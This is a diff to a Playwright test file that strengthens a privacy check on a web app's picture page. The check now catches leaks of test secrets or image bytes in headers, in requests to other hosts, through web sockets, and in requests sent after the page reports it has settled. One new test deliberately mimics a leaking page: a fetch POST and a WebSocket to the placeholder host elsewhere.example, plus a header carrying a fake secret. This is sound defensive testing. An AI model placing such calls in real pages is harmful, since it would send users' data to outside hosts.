@@ -117,24 +117,74 @@ test('picture page draws on the dark surface with the dark card colour', async (
   );
 });
 
-// Every request the page makes, with its whole address and body, from the moment it is called.
-type Seen = { method: string; url: string; body: string; bytes: Buffer | null };
-function recordRequests(page: Page): Seen[] {
-  const seen: Seen[] = [];
+// Every request the page makes, with its whole address, headers and body, and every web socket it opens, from the moment
+// it is called.
+type Seen = {
+  method: string;
+  url: string;
+  body: string;
+  headers: string;
+  bytes: Buffer | null;
+};
+function recordRequests(page: Page): { requests: Seen[]; sockets: string[] } {
+  const requests: Seen[] = [];
+  const sockets: string[] = [];
   page.on('request', (request) =>
-    seen.push({
+    requests.push({
       method: request.method(),
       url: request.url(),
       body: request.postData() ?? '',
+      headers: JSON.stringify(request.headers()),
       bytes: request.postDataBuffer(),
     }),
   );
-  return seen;
+  page.on('websocket', (socket) => sockets.push(socket.url()));
+  return { requests, sockets };
 }
 
 const SECRET_PATH = '/v9/ledger-zebra-7741';
 const SECRET_BODY = '{\n  "token": "quartz-secret-3391"\n}';
 const IMAGE_FILE = 'src/test-support/fixtures/sample-image.png';
+
+// What the page may send: the session (a POST with no body), the template's fonts and the app's own files, all on the
+// page's own host with no query. Anything else is named, and so is anything that carries the data, in an address, a
+// header or a body, or the image's bytes.
+function leaksIn(
+  seen: { requests: Seen[]; sockets: string[] },
+  origin: string,
+  secrets: string[],
+  image: Buffer,
+): string[] {
+  const leaks: string[] = [];
+  for (const socket of seen.sockets) leaks.push(`web socket ${socket}`);
+  for (const request of seen.requests) {
+    const url = new URL(request.url);
+    const line = `${request.method} ${request.url} ${request.body}`;
+    const session = request.method === 'POST' && url.pathname === SESSION && url.search === '';
+    const font = request.method === 'GET' && url.pathname === FONT && url.search === '';
+    // The app's own files, loaded on demand: no query, no body.
+    const bundle =
+      request.method === 'GET' &&
+      !url.pathname.startsWith('/api/') &&
+      !url.pathname.startsWith('/hubs/') &&
+      request.body === '';
+    if (url.origin !== origin) leaks.push(`other host: ${line}`);
+    else if (!((session && request.body === '') || font || bundle))
+      leaks.push(`unexpected: ${line}`);
+    const text = decodeURIComponent(`${request.url} ${request.body} ${request.headers}`);
+    for (const secret of secrets)
+      if (text.includes(secret)) leaks.push(`carries ${secret}: ${line}`);
+    if (request.bytes !== null && request.bytes.includes(image.subarray(0, 64)))
+      leaks.push(`carries the image: ${line}`);
+  }
+  return leaks;
+}
+
+const SECRETS = ['ledger-zebra-7741', 'quartz-secret-3391'];
+const nextFrames = (page: Page) =>
+  page.evaluate(async () => {
+    for (let frame = 0; frame < 3; frame++) await new Promise((r) => requestAnimationFrame(r));
+  });
 
 test('picture page sends nothing but the session and the template fonts, and nothing of the data or the image', async ({
   mount,
@@ -142,7 +192,7 @@ test('picture page sends nothing but the session and the template fonts, and not
 }) => {
   await stubSession(page);
   await mount(<AppRoutes />, { hooksConfig: { route: ROUTE } });
-  const requests = recordRequests(page);
+  const seen = recordRequests(page);
   await page.getByTestId('picture-images').setInputFiles(IMAGE_FILE);
   await choose(
     page,
@@ -153,31 +203,46 @@ test('picture page sends nothing but the session and the template fonts, and not
 
   await expect(settled(page)).toHaveAttribute('data-settled', 'true');
   await expect(settled(page)).not.toHaveAttribute('data-error', /.*/);
+  // Anything sent after it said settled is looked at too.
+  await nextFrames(page);
   const origin = new URL(page.url()).origin;
-  const png = fs.readFileSync(IMAGE_FILE);
-  const unexpected = requests.filter((seen) => {
-    const url = new URL(seen.url);
-    const session = seen.method === 'POST' && url.pathname === SESSION && url.search === '';
-    const font = seen.method === 'GET' && url.pathname === FONT && url.search === '';
-    // The app's own files, loaded on demand: no query, no body.
-    const bundle =
-      seen.method === 'GET' &&
-      url.origin === origin &&
-      !url.pathname.startsWith('/api/') &&
-      !url.pathname.startsWith('/hubs/') &&
-      seen.body === '';
-    return !((session && seen.body === '') || font || bundle);
-  });
-  expect(unexpected.map((seen) => `${seen.method} ${seen.url} ${seen.body}`)).toEqual([]);
+  expect(leaksIn(seen, origin, SECRETS, fs.readFileSync(IMAGE_FILE))).toEqual([]);
   // The session and the fonts were asked for, so the check above looked at something.
-  expect(requests.some((seen) => new URL(seen.url).pathname === SESSION)).toBe(true);
-  expect(requests.some((seen) => new URL(seen.url).pathname === FONT)).toBe(true);
-  for (const seen of requests) {
-    const text = decodeURIComponent(`${seen.url} ${seen.body}`);
-    expect(text).not.toContain('ledger-zebra-7741');
-    expect(text).not.toContain('quartz-secret-3391');
-    expect(seen.bytes === null || !seen.bytes.includes(png.subarray(0, 64))).toBe(true);
-  }
+  expect(seen.requests.some((request) => new URL(request.url).pathname === SESSION)).toBe(true);
+  expect(seen.requests.some((request) => new URL(request.url).pathname === FONT)).toBe(true);
+});
+
+test('the privacy check names a leak in a header, to another host, in a web socket and after settled', async ({
+  mount,
+  page,
+}) => {
+  await stubSession(page);
+  await page.route('https://elsewhere.example/**', (route) => route.abort());
+  await mount(<AppRoutes />, { hooksConfig: { route: ROUTE } });
+  const seen = recordRequests(page);
+  await choose(page, pictureFile({ data: { ...call, path: SECRET_PATH } }));
+  await expect(settled(page)).toHaveAttribute('data-settled', 'true');
+  // What a page that leaked would do, after it said settled.
+  await page.evaluate(() => {
+    void fetch('/api/render/draft%3Atalk%400/session', {
+      method: 'POST',
+      headers: { 'X-Debug': 'ledger-zebra-7741' },
+    }).catch(() => undefined);
+    void fetch('https://elsewhere.example/collect', { method: 'POST', body: 'hello' }).catch(
+      () => undefined,
+    );
+    new WebSocket('wss://elsewhere.example/live').addEventListener('error', () => undefined);
+  });
+  await nextFrames(page);
+
+  const leaks = leaksIn(seen, new URL(page.url()).origin, SECRETS, Buffer.from([]));
+  expect(leaks.some((leak) => leak.startsWith('carries ledger-zebra-7741'))).toBe(true);
+  expect(
+    leaks.some((leak) => leak.startsWith('other host: POST https://elsewhere.example/collect')),
+  ).toBe(true);
+  expect(leaks.some((leak) => leak.startsWith('web socket wss://elsewhere.example/live'))).toBe(
+    true,
+  );
 });
 
 test('picture page ends with the reason when its drawing throws while it renders', async ({
